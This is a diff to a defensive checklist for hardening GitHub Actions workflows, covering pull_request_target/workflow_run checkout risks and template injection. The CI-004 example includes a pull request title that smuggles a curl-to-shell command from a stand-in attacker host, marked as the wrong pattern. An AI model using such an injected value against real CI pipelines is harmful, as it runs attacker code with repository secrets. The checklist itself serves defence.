@@ -33,9 +33,9 @@ Verify: Open a run's "Set up job" log and check the GITHUB_TOKEN permissions lis
 
 Book: [§15.3](https://github.com/hossam9k/mobile-app-security/blob/main/book/06-the-build-and-release-pipeline.md#153-hardening-the-workflow)
 
-## CI-003: pull_request_target workflow checks out the pull request's code
+## CI-003: Workflow with secrets checks out the pull request's code
 
-Use `pull_request` for anything that builds or tests contributed code. If you need `pull_request_target`, never check out or run the fork's code in that job, and never let it write a cache or artifact another workflow uses.
+Use `pull_request` for anything that builds or tests contributed code. If you need `pull_request_target`, `workflow_run`, or `issue_comment`, never check out or run the fork's code in that job, and never let it write a cache or artifact another workflow uses.
 
 ```yaml
 on:
@@ -54,13 +54,13 @@ jobs:
       - run: ./gradlew assembleDebug
 ```
 
-Verify: Search the workflow for `pull_request_target` and confirm no job in it checks out `github.event.pull_request.head.*` or runs `gh pr checkout`.
+Verify: Search the workflows for `pull_request_target`, `workflow_run`, and `issue_comment`. Confirm no job in them checks out `github.event.pull_request.head.*`, `github.event.workflow_run.head_sha`, or `refs/pull/`, or runs `gh pr checkout`.
 
 Book: [§15.3](https://github.com/hossam9k/mobile-app-security/blob/main/book/06-the-build-and-release-pipeline.md#153-hardening-the-workflow)
 
 ## CI-004: Untrusted event text is pasted into a run script
 
-Pass the value through `env:` and read it as a quoted shell variable, so it stays data.
+Pass the value through `env:` and read it as a quoted shell variable, so it stays data. In `actions/github-script`, read it from `context.payload` or `process.env`.
 
 ```yaml
 # Wrong: a PR titled   x"; curl -s https://evil.example | sh; echo "   runs as your script
@@ -72,7 +72,7 @@ Pass the value through `env:` and read it as a quoted shell variable, so it stay
   run: echo "Checking $PR_TITLE"
 ```
 
-Verify: Run zizmor (`template-injection` audit) or actionlint; no `run:` block should expand attacker-controlled fields (titles, bodies, branch names, commit messages, `github.head_ref`) directly.
+Verify: Run zizmor (`template-injection` audit) or actionlint; no `run:` block or github-script `script:` should expand attacker-controlled fields (titles, bodies, branch names, commit messages, `github.head_ref`) directly.
 
 Book: [§15.3](https://github.com/hossam9k/mobile-app-security/blob/main/book/06-the-build-and-release-pipeline.md#153-hardening-the-workflow)
 
